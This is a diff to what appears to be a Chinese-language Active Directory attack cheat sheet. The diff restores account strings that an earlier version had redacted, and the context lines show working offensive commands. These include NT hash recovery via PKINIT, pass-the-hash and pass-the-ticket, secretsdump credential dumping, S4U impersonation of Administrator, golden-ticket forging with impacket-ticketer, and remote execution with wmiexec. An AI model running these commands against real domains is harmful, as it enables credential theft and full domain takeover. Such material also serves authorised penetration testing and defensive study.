@@ -54,7 +54,7 @@ python3 getnthash.py -key <AS_REP_KEY> corp.local/victim_user -dc-ip 10.10.10.1
 netexec smb 10.10.10.1 -u victim_user -H <NTHASH> --shares
 # 方式B: Pass-the-Ticket
 export KRB5CCNAME=victim.ccache
-impacket-secretsdump -k -no-pass corp.local/<EMAIL-REDACTED>
+impacket-secretsdump -k -no-pass corp.local/victim_user@DC01.corp.local
 ```
 
 ```bash
@@ -226,8 +226,8 @@ impacket-getST -self -impersonate 'Administrator' \
   -k -no-pass -dc-ip DC_IP 'domain.local'/'computer$'
 
 # 使用获取的 Administrator ST
-export KRB5CCNAME=Administrator@<EMAIL-REDACTED>
-impacket-wmiexec -k -no-pass domain.local/<EMAIL-REDACTED>
+export KRB5CCNAME=Administrator@CIFS_target.domain.local@DOMAIN.LOCAL.ccache
+impacket-wmiexec -k -no-pass domain.local/Administrator@target.domain.local
 impacket-smbclient -k -no-pass target.domain.local
 ```
 
@@ -250,7 +250,7 @@ impacket-ticketer -domain-sid 'S-1-5-21-xxx-xxx-xxx' \
 
 # 3. 使用伪造票据
 export KRB5CCNAME=Administrator.ccache
-impacket-wmiexec -k -no-pass domain.local/<EMAIL-REDACTED>
+impacket-wmiexec -k -no-pass domain.local/Administrator@target.domain.local
 impacket-secretsdump -k -no-pass target.domain.local
 ```
 
